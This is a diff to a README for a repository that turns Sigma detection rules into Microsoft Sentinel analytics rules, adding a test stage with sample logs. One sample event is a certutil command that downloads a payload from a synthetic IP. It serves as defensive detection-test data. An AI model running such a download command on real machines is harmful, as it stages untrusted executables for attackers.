@@ -11,12 +11,13 @@ Microsoft Sentinel as Scheduled analytics rules when merged to `main`.
                   lint YAML                           build KQL payloads
                   check Sigma syntax                  (approval gate)
                   check metadata                      deploy to Sentinel
+                  test against sample logs
                   convert to KQL
 ```
 
 | Stage | Workflow | Trigger | What it does |
 |---|---|---|---|
-| CI | `.github/workflows/ci.yml` | Pull request | Lints, validates, converts each rule to KQL and attaches the result as an artifact |
+| CI | `.github/workflows/ci.yml` | Pull request | Lints, validates, tests each rule against sample logs, converts it to KQL and attaches the result as an artifact |
 | CD build | `.github/workflows/cd.yml` | Push to `main` | Rebuilds the Sentinel payloads from the merged rules |
 | CD deploy | `.github/workflows/cd.yml` | Push to `main`, once enabled | Logs in to Azure with OIDC and creates or updates each rule |
 
@@ -27,6 +28,8 @@ subscription. Enable it with the steps under [Connect to Sentinel](#connect-to-s
 
 ```
 rules/windows/            Sigma rules, one file per detection
+tests/windows/            Sample logs, one .jsonl file per rule
+scripts/test_rules.py     Runs each rule against its sample logs
 scripts/sentinel.py       Sigma to KQL conversion and Sentinel payload mapping
 scripts/validate_metadata.py   CI gate for required fields and ATT&CK tags
 scripts/deploy.py         Dry-run build, or deployment to Sentinel
@@ -41,7 +44,34 @@ scripts/deploy.py         Dry-run build, or deployment to Sentinel
    The UUID becomes the Sentinel rule ID, so later edits update the same rule.
 3. Include one ATT&CK tactic tag and one technique tag, for example
    `attack.execution` and `attack.t1059.001`.
-4. Open a pull request. CI must pass before merge.
+4. Add a test log at the same path under `tests/` (see [Test logs](#test-logs)).
+5. Open a pull request. CI must pass before merge.
+
+## Test logs
+
+Every rule has a log file with the same name under `tests/`, for example
+`rules/windows/proc_creation_certutil_download.yml` is tested by
+`tests/windows/proc_creation_certutil_download.jsonl`. Each line is one
+process-creation event using Sigma field names (`Image`, `CommandLine`,
+`ParentImage`), which are the Sysmon Event ID 1 field names:
+
+```json
+{"_expect": "match", "Image": "C:\\Windows\\System32\\certutil.exe", "CommandLine": "certutil.exe -urlcache -split -f http://198.51.100.23/payload.exe C:\\Users\\Public\\p.exe", "ParentImage": "C:\\Windows\\System32\\cmd.exe"}
+{"_expect": "no_match", "Image": "C:\\Windows\\System32\\certutil.exe", "CommandLine": "certutil.exe -hashfile C:\\Temp\\setup.msi SHA256", "ParentImage": "C:\\Windows\\explorer.exe"}
+```
+
+- `"_expect": "match"` is malicious activity the rule must detect.
+- `"_expect": "no_match"` is a benign look-alike the rule must ignore, usually
+  the same binary with normal arguments.
+
+CI fails if a rule has no log file, if a log lacks either kind of event, if a
+`match` event is missed, or if a `no_match` event fires. All hosts, users, IP
+addresses and domains in the logs are synthetic.
+
+The tests evaluate the Sigma logic with a small matcher in
+`scripts/test_rules.py`. They prove the rule logic is right; they do not run
+the converted KQL in Sentinel, so field-mapping problems in a real workspace
+still need a check there.
 
 ## Run locally
 
@@ -50,6 +80,7 @@ pip install -r requirements.txt
 yamllint rules/
 sigma check --fail-on-issues -x attacktag -x d3_fendtag rules/
 python scripts/validate_metadata.py
+python scripts/test_rules.py
 python scripts/deploy.py --dry-run        # writes build/*.kql and build/*.json
 ```
 
